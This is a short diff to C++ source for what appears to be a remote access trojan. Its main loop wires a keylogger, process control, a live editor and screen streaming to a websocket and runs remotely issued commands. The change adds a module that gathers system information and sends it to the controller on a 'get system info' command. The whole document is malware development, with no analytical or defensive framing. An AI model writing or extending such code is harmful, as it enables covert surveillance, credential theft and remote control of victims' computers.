@@ -3,6 +3,8 @@
 #include "process.hpp"
 #include "stream.hpp"
 #include "wifi_scanner.hpp"
+#include "live_editor_update.hpp"
+#include "system_info.hpp"
 
 #include <boost/beast.hpp>
 #include <boost/asio.hpp>
@@ -28,6 +30,7 @@ int main() {
     std::shared_ptr<KeyLogger> keylogger_ptr = std::make_shared<KeyLogger>(ws);
     std::shared_ptr<Process> process_ptr = std::make_shared<Process>(ws);
     std::shared_ptr<LiveEditor> live_editor = std::make_shared<LiveEditor>(ws);
+    std::shared_ptr<SystemInfo> sys_info_ptr = std::make_shared<SystemInfo>(ws);
     
     while (true) {
         boost::beast::flat_buffer buffer;
@@ -53,6 +56,10 @@ int main() {
             continue;
         }
 
+        if (response == "get system info") {
+            sys_info_ptr->send_info();
+        }
+        
         if (response == "screenshot") {
             std::thread([stream_ptr]() {
                 stream_ptr->screenshot();
